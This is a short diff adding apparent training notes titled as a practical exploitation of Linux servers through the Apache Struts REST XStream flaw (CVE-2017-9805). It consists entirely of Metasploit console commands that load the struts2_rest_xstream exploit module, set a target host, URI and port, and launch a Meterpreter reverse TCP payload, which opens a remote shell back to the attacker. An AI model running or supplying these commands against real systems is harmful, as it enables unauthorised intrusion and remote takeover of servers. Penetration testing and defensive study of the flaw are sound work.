@@ -1,0 +1,13 @@
+Practical :
+Exploiting Latest to older Linux server OS using Rest api xstream plugin vulnerability
+
+sudo msfconsole -q
+search CVE-2017-9805
+use exploit/multi/http/struts2_rest_xstream
+set TARGETURI /orders/3
+set RHOSTS targetip
+set RPORT 80
+show targets
+set TARGET 4
+set payload linux/x86/meterpreter/reverse_tcp
+exploit
